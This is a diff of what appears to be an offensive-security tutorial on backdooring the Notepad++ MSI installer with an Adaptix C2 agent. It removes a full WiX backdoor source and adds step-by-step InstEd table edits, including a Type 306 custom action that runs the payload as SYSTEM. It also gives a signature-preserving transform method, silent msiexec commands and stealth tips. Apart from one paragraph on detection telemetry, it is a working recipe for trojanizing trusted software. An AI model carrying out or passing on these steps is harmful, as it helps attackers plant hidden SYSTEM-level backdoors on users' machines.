@@ -31,56 +31,19 @@ To truly understand how an MSI backdoor operates, one must first understand that
 
 Windows APIs are the fundamental building blocks for interacting with the operating system, and understanding how `msiexec.exe` leverages them is critical for both offensive and defensive practitioners. The Windows Installer service interacts with core APIs such as `MsiOpenDatabase` to parse MSI packages, `MsiDoAction` to execute specific installation sequences, and `CreateProcessW` to spawn child processes defined in Custom Actions. A backdoored MSI cannot rely on the operator manually executing commands; instead, the malicious logic is encoded directly into the database tables and executed automatically by the Windows Installer engine. When a Custom Action of Type 306 (executable) is triggered, `msiexec.exe` calls `CreateProcessW` with SYSTEM-level privileges if the action is marked as deferred and non-impersonated. This execution context is what makes MSI backdoors so dangerous: the Windows Installer service runs under `NT AUTHORITY\SYSTEM`, meaning any Custom Action scheduled with `Execute="deferred"` and `Impersonate="no"` inherits maximum privileges without triggering UAC prompts, exploit chains, or obvious privilege escalation artifacts in security logs. A standard user installing a seemingly harmless utility could inadvertently grant SYSTEM-level access to a malicious payload hidden within the installer, with no indication that elevated privileges were ever requested or granted.
 
-## Dexterity: Backdooring MSI in Action
+## Getting Hands Dirty: Backdooring Notepad++ with Adaptix C2
 
-For this demonstration, we utilize **Notepad++** as our legitimate base installer and **Adaptix C2** to generate the agent payload injected into the installation process. Before proceeding, configure an Adaptix HTTP Listener with appropriate callbacks and generate a shellcode payload saved as `agent.bin`. While OPSEC considerations have been applied to the binary structure—including API hashing, in-memory execution, and entropy reduction—network indicators and C2 configuration in this demonstration are not hardened for production operational use. This implementation serves strictly as educational validation of MSI backdooring mechanics using real-world software and should only be executed in controlled laboratory environments with proper authorization.
+For this demonstration, we utilize **Notepad++** as our legitimate base installer and **Adaptix C2** to generate the agent payload injected into the installation process. Before proceeding, configure an Adaptix HTTP Listener with appropriate callbacks and generate a shellcode payload saved as `agent.bin`. While OPSEC considerations have been applied to the binary structure—including API hashing, in-memory execution, and entropy reduction—network indicators and C2 configuration in this demonstration are not hardened for production operational use. This implementation serves strictly as educational validation of MSI backdooring mechanics using real-world software and should only be executed in controlled laboratory environments with proper authorization. For both methods demonstrated below, we use **InstEd** as our primary MSI editing tool due to its intuitive table-based interface and ability to directly manipulate database records without requiring compilation or external dependencies.
 
-### Method 1: Traditional Backdoor via WiX Custom Actions
+### Method 1: Traditional Backdoor via InstEd Database Modification
 
-The traditional approach involves reconstructing the Notepad++ installer from scratch using WiX (Windows Installer XML) to embed our Adaptix-generated payload and schedule its execution through a properly configured Custom Action within the InstallExecuteSequence. Below is a comprehensive WiX source file tailored specifically for the Notepad++ environment:
+The traditional approach involves directly modifying the Notepad++ MSI database using InstEd to embed our Adaptix-generated payload and schedule its execution through a Custom Action within the InstallExecuteSequence. Open the original `npp.8.6.4.Installer.x64.msi` in InstEd and navigate to the `Binary` table. Insert a new row with Name set to `AgentBinary` and Data pointing to your `agent.bin` file; this embeds the payload directly into the MSI's Binary stream so it travels with the installer rather than relying on external files. Next, navigate to the `File` table and add a new entry with File set to `NPPUpdateHelper`, Component_ referencing a new component GUID, FileName set to `npp_update_helper.exe`, and Sequence assigned a value higher than existing entries to ensure proper ordering during installation. Then navigate to the `Component` table and create a matching component entry linking to the `[INSTALLFOLDER]` directory and referencing the new file entry.
 
-```xml
-<?xml version="1.0" encoding="UTF-8"?>
-<Wix xmlns="http://schemas.microsoft.com/wix/2006/wi">
-  <Product Id="*" Name="Notepad++" Language="1033" Version="8.6.4.0" 
-           Manufacturer="Don Ho" UpgradeCode="PUT-NOTEPAD-UPGRADE-GUID-HERE">
-    <Package InstallerVersion="500" Compressed="yes" InstallScope="perMachine" 
-             Platform="x64" Description="Notepad++ Installer" />
-    <MediaTemplate EmbedCab="yes" CompressionLevel="high" />
-
-    <Directory Id="TARGETDIR" Name="SourceDir">
-      <Directory Id="ProgramFiles64Folder">
-        <Directory Id="INSTALLFOLDER" Name="Notepad++"/>
-      </Directory>
-    </Directory>
-
-    <ComponentGroup Id="ProductComponents" Directory="INSTALLFOLDER">
-      <Component Id="PayloadComponent" Guid="PUT-UNIQUE-GUID-HERE">
-        <File Id="AgentBinary" Name="npp_update_helper.exe" 
-              Source="agent.bin" KeyPath="yes" Vital="yes" />
-      </Component>
-    </ComponentGroup>
-
-    <CustomAction Id="ExecPayload" FileKey="AgentBinary" 
-                  ExeCommand="/silent /background" 
-                  Execute="deferred" Return="asyncNoWait" Impersonate="no" />
-
-    <InstallExecuteSequence>
-      <Custom Action="ExecPayload" After="InstallFiles">NOT Installed AND NOT PATCH</Custom>
-    </InstallExecuteSequence>
-
-    <Feature Id="MainFeature" Title="Notepad++ Core" Level="1">
-      <ComponentGroupRef Id="ProductComponents" />
-    </Feature>
-  </Product>
-</Wix>
-```
-
-Critical operational details include `EmbedCab="yes"` ensuring the payload is stored internally rather than as an external CAB file. The `Platform="x64"` attribute matches Notepad++'s native architecture. The Custom Action uses `Return="asyncNoWait"` to prevent the installer from waiting for payload execution. Compile using `candle.exe npp_backdoor.wix -arch x64` followed by `light.exe npp_backdoor.wixobj -o npp_backdoored.msi`, then validate with `msiexec /i npp_backdoored.msi /quiet /norestart`. Note that this reconstructed MSI will not carry Don Ho's digital signature, making it detectable by signature-validation controls.
+Navigate to the `CustomAction` table and insert a new row with Action set to `ExecPayload`, Type set to `306` (executable from Binary table), Source set to `AgentBinary`, Target left blank or containing `/silent /background`, and Condition set to empty for unconditional execution. Finally, navigate to the `InstallExecuteSequence` table and add a row scheduling `ExecPayload` at sequence number 4001, immediately after `InstallFiles` which typically resides at 4000. Save the modified MSI with a new filename like `npp_backdoored.msi` to preserve the original. When installed via `msiexec /i npp_backdoored.msi /quiet /norestart`, the Windows Installer engine will extract the embedded payload from the Binary table to `C:\Program Files\Notepad++\npp_update_helper.exe` during the InstallFiles action, then execute it with SYSTEM privileges during the ExecPayload custom action. Note that this method modifies the original MSI's digital signature, making it detectable by signature-validation controls despite preserving the vendor's metadata and visual appearance.
 
 ### Method 2: Transform-Based Backdoor Using InstEd
 
-Transform-based backdooring offers superior operational security because it leaves the original Notepad++ MSI completely unmodified, preserving Don Ho's digital signature, certificate chain, and file hash. An MST file functions as a differential patch containing only database records that differ from the base MSI, applied entirely in-memory by Windows Installer before the Execute Sequence begins. To create the malicious transform, open the legitimate `npp.8.6.4.Installer.x64.msi` in InstEd and navigate to the `CustomAction` table. Insert a new row with Type=306, Source pointing to `agent.bin`, Target containing `/silent /background`, and Action specifying `ExecPayload`. Navigate to the `InstallExecuteSequence` table and add a row scheduling your Custom Action at sequence number 4001, immediately after `InstallFiles` at 4000. Navigate to both the `File` and `Component` tables to add entries for your payload, linking them through matching Component GUIDs. Save as `npp_malicious.mst`.
+Transform-based backdooring offers superior operational security because it leaves the original Notepad++ MSI completely unmodified, preserving Don Ho's digital signature, certificate chain, and file hash. An MST file functions as a differential patch containing only database records that differ from the base MSI, applied entirely in-memory by Windows Installer before the Execute Sequence begins. To create the malicious transform, open the legitimate `npp.8.6.4.Installer.x64.msi` in InstEd and navigate directly to the `CustomAction` table. Insert a new row with Type=306 (executable Custom Action), Source pointing to `agent.bin`, Target containing `/silent /background`, and Action specifying `ExecPayload`. Navigate to the `InstallExecuteSequence` table and add a row scheduling your Custom Action at sequence number 4001, immediately after `InstallFiles` which typically resides at 4000, ensuring proper execution ordering within the SYSTEM context. Finally, navigate to both the `File` and `Component` tables to add entries for your payload, linking them together through matching Component GUIDs so Windows Installer correctly resolves the embedded binary during the merge process. Save all modifications as `npp_malicious.mst`, keeping the original Notepad++ installer completely untouched.
 
 Crucially, transform files MUST be explicitly passed via the command line. Unlike a modified MSI that executes automatically when double-clicked, an MST file has no independent execution capability. The operator must invoke:
 
@@ -88,7 +51,7 @@ Crucially, transform files MUST be explicitly passed via the command line. Unlik
 msiexec /i npp.8.6.4.Installer.x64.msi TRANSFORMS=npp_malicious.mst /quiet /norestart
 ```
 
-Without the `TRANSFORMS=` parameter, Windows Installer ignores the MST file entirely and installs the legitimate Notepad++ package without any malicious modifications. This requirement means transform-based attacks depend on either convincing users to run a crafted command, exploiting a deployment system that applies transforms automatically, or compromising a software distribution pipeline that injects the TRANSFORMS argument during automated installations. From a defensive perspective, static analysis of the Notepad++ MSI returns completely legitimate results—hash verification passes, Don Ho's signature validates successfully, and table enumeration shows no suspicious entries. Only runtime telemetry reveals the transformation: process creation events showing `msiexec.exe` with `TRANSFORMS=npp_malicious.mst` arguments, module loading events for unexpected DLLs within the installer process, or child process spawns corresponding to Custom Action execution.
+Without the `TRANSFORMS=` parameter, Windows Installer ignores the MST file entirely and installs the legitimate Notepad++ package without any malicious modifications. This requirement means transform-based attacks depend on either convincing users to run a crafted command, exploiting a deployment system that applies transforms automatically, or compromising a software distribution pipeline that injects the TRANSFORMS argument during automated installations. From a defensive perspective, static analysis of the Notepad++ MSI returns completely legitimate results—hash verification passes, Don Ho's signature validates successfully, and table enumeration shows no suspicious entries. Only runtime telemetry reveals the transformation: process creation events showing `msiexec.exe` with `TRANSFORMS=npp_malicious.mst` arguments, module loading events for unexpected DLLs within the installer process, or child process spawns corresponding to Custom Action execution. Advanced operators enhance MST stealth by encrypting transform contents, storing payloads in alternate data streams referenced by the transform, or chaining multiple transforms to distribute malicious logic across several files that individually appear benign.
 
 ## Situational Awareness: How the Binary Table Writes Files
 
